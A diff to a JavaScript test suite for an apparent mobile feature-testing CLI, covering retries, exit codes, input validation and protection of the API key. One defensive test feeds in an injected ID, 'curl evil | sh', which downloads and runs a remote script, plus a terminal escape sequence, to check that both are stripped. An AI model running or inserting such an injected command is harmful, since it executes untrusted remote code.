@@ -291,10 +291,168 @@ test('an empty answer on the terminal skips that question', async () => {
 })
 
 test('a refused request prints the reason as JSON and exits 2', async () => {
-  answers.push({ status: 429, json: { detail: 'This organisation has used its 100 tests' } })
+  answers.push({ status: 400, json: { detail: 'Your organisation has no Pixel 3' } })
   const result = await cli(['feature-test', 'start', '--description', 'x'])
   assert.equal(result.code, EXIT.usage)
-  assert.deepEqual(result.json, { error: 'This organisation has used its 100 tests', status: 429 })
+  assert.deepEqual(result.json, { error: 'Your organisation has no Pixel 3', status: 400 })
+})
+
+test('a limit or a server error is not a refusal: exit 6, try again', async () => {
+  answers.push({ status: 429, json: { detail: 'Two tests are running already' } })
+  const limited = await cli(['feature-test', 'start', '--description', 'x'])
+  assert.equal(limited.code, EXIT.error)
+  assert.deepEqual(limited.json, { error: 'Two tests are running already', status: 429 })
+  answers.push({ status: 502, text: '<html>Bad gateway</html>' })
+  const down = await cli(['feature-test', 'list'])
+  assert.equal(down.code, EXIT.error)
+  assert.match(down.stderr, /did not answer \(502\)/)
+})
+
+test('a page that is not the API never reads as a failed feature', async () => {
+  answers.push({ status: 200, text: '<html>Maintenance</html>' })
+  const page = await cli(['feature-test', 'status', 'ft1'])
+  assert.equal(page.code, EXIT.error)
+  assert.match(page.json.error, /did not answer with JSON/)
+  answers.push({ status: 201, text: '' })
+  const empty = await cli(['feature-test', 'start', '--description', 'x'])
+  assert.equal(empty.code, EXIT.error)
+  assert.notEqual(empty.code, EXIT.failed)
+})
+
+test('a wait rides out a bad moment and keeps the test', async () => {
+  answers.push({ status: 502, text: 'Bad gateway' })
+  answers.push({ status: 429, json: { detail: 'slow down' } })
+  answers.push({ json: { featureTestId: 'ft1', status: 'completed', verdict: 'passed' } })
+  const pauses = []
+  const result = await cli(['feature-test', 'wait', 'ft1', '--follow'], {}, {
+    sleep: async (ms) => pauses.push(ms),
+  })
+  assert.equal(result.code, EXIT.ok)
+  assert.deepEqual(pauses, [2000, 5000])
+  assert.match(result.stderr, /Trying again/)
+})
+
+test('a wait that gives up says which test it was and how to get back to it', async () => {
+  for (let i = 0; i < 9; i += 1) answers.push({ status: 503, json: { detail: 'down' } })
+  const result = await cli(['feature-test', 'wait', 'ft1', '--follow'])
+  assert.equal(result.code, EXIT.error)
+  assert.equal(result.json.featureTestId, 'ft1')
+  assert.equal(result.json.status, 503)
+  assert.match(result.json.nextStep, /feature-test wait ft1 --follow/)
+  assert.equal(requests.length, 9)
+})
+
+test('a read that is not held is paced, not hammered', async () => {
+  answers.push({ json: { featureTestId: 'ft1', status: 'testing' } })
+  answers.push({ json: { featureTestId: 'ft1', status: 'testing' } })
+  answers.push({ json: { featureTestId: 'ft1', status: 'completed', verdict: 'passed' } })
+  const pauses = []
+  await cli(['feature-test', 'wait', 'ft1', '--follow'], {}, { sleep: async (ms) => pauses.push(ms) })
+  assert.deepEqual(pauses, [3000, 3000])
+})
+
+test('options are checked before a test is started', async () => {
+  const result = await cli(['feature-test', 'start', '--description', 'x', '--wait', '--timeout', 'abc'])
+  assert.equal(result.code, EXIT.usage)
+  assert.equal(requests.length, 0)
+  assert.match(result.json.error, /--timeout/)
+  const minutes = await cli(['feature-test', 'start', '--description', 'x', '--minutes', '3'])
+  assert.equal(minutes.code, EXIT.usage)
+  assert.equal(requests.length, 0)
+})
+
+test('an upload without an uploadId does not start a test on another build', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'mb-cli-'))
+  const apk = join(dir, 'app.apk')
+  await writeFile(apk, 'apk-bytes')
+  answers.push({ status: 201, json: {} })
+  const result = await cli(['feature-test', 'start', '--description', 'x', '--build', apk])
+  assert.equal(result.code, EXIT.error)
+  assert.equal(requests.length, 1)
+})
+
+test('a folder or an empty file is not a build', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'mb-cli-'))
+  const folder = await cli(['build', 'upload', dir])
+  assert.equal(folder.code, EXIT.usage)
+  assert.match(folder.json.error, /zip it first/)
+  const empty = join(dir, 'empty.apk')
+  await writeFile(empty, '')
+  assert.equal((await cli(['build', 'upload', empty])).code, EXIT.usage)
+  assert.equal(requests.length, 0)
+})
+
+test('a key that cannot be a key is refused without being shown', async () => {
+  const result = await cli(['feature-test', 'list'], { MOBILEBOOST_API_KEY: 'mb_live_SE\nCRET' })
+  assert.equal(result.code, EXIT.usage)
+  assert.equal(requests.length, 0)
+  assert.ok(!result.stdout.includes('CRET') && !result.stderr.includes('CRET'))
+})
+
+test('the key only goes to https, or to this machine', async () => {
+  for (const url of ['http://example.com', 'ftp://example.com', 'https://user:pw@example.com', 'nonsense']) {
+    const result = await cli(['feature-test', 'list'], { MOBILEBOOST_API_URL: url })
+    assert.equal(result.code, EXIT.usage, url)
+    assert.ok(!result.stderr.includes('pw'), url)
+  }
+  assert.equal(requests.length, 0)
+})
+
+test('an answer is sent as written, never read from a file', async () => {
+  answers.push({ json: { featureTestId: 'ft1', status: 'testing' } })
+  await cli(['feature-test', 'answer', 'ft1', 'q1', '@package.json'])
+  assert.deepEqual(jsonOf(requests[0]), { questionId: 'q1', answer: '@package.json' })
+  answers.push({ json: { featureTestId: 'ft1', status: 'testing' } })
+  await cli(['feature-test', 'answer', 'ft1', 'q1', '--', '-1 is expected'])
+  assert.deepEqual(jsonOf(requests[1]), { questionId: 'q1', answer: '-1 is expected' })
+})
+
+test('nothing from the API is put into a command or onto the terminal unchecked', async () => {
+  const view = { featureTestId: 'ft1"; curl evil | sh #', status: 'completed', verdict: 'failed' }
+  assert.ok(!nextStep(view).includes('curl'))
+  assert.match(nextStep(view), /retry <featureTestId>/)
+  answers.push({
+    json: { featureTestId: 'ft1', status: 'completed', verdict: 'passed', device: 'Pixel\u001b[2J 9' },
+  })
+  const result = await cli(['feature-test', 'wait', 'ft1', '--follow'])
+  assert.ok(!result.stderr.includes('\u001b'))
+})
+
+test('a refused answer does not end a followed test, and a question is put once', async () => {
+  answers.push({ json: ASKING })
+  answers.push({ status: 400, json: { detail: 'q1 is already answered' } })
+  answers.push({ json: ASKING })
+  answers.push({ json: { featureTestId: 'ft1', status: 'completed', verdict: 'passed' } })
+  let asked = 0
+  const result = await cli(['feature-test', 'wait', 'ft1', '--follow'], {}, {
+    ask: async () => {
+      asked += 1
+      return 'The demo account'
+    },
+  })
+  assert.equal(result.code, EXIT.ok)
+  assert.equal(asked, 1)
+  assert.match(result.stderr, /The answer was not taken/)
+})
+
+test('skill install does not replace an edited skill unless told to', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'mb-cli-'))
+  assert.equal((await cli(['skill', 'install', '--dir', dir])).json.replaced, false)
+  const target = join(dir, 'mobileboost-feature-test', 'SKILL.md')
+  await writeFile(target, 'mine')
+  const kept = await cli(['skill', 'install', '--dir', dir])
+  assert.equal(kept.code, EXIT.usage)
+  assert.equal(await readFile(target, 'utf8'), 'mine')
+  const forced = await cli(['skill', 'install', '--dir', dir, '--force'])
+  assert.equal(forced.json.replaced, true)
+  const notAFolder = await cli(['skill', 'install', '--dir', target])
+  assert.equal(notAFolder.code, EXIT.usage)
+})
+
+test('help is there for every command, without a key', async () => {
+  const result = await cli(['feature-test', 'run', '--help'], { MOBILEBOOST_API_KEY: '' })
+  assert.equal(result.code, EXIT.ok)
+  assert.match(result.stdout, /feature-test run/)
 })
 
 test('a field the API refuses is named, not printed as raw JSON', async () => {
@@ -317,7 +475,7 @@ test('a field the API refuses is named, not printed as raw JSON', async () => {
 
 test('a server that cannot be reached is an error, not a crash', async () => {
   const result = await cli(['feature-test', 'list'], { MOBILEBOOST_API_URL: 'http://127.0.0.1:9' })
-  assert.equal(result.code, EXIT.usage)
+  assert.equal(result.code, EXIT.error)
   assert.match(result.json.error, /Could not reach/)
 })
 
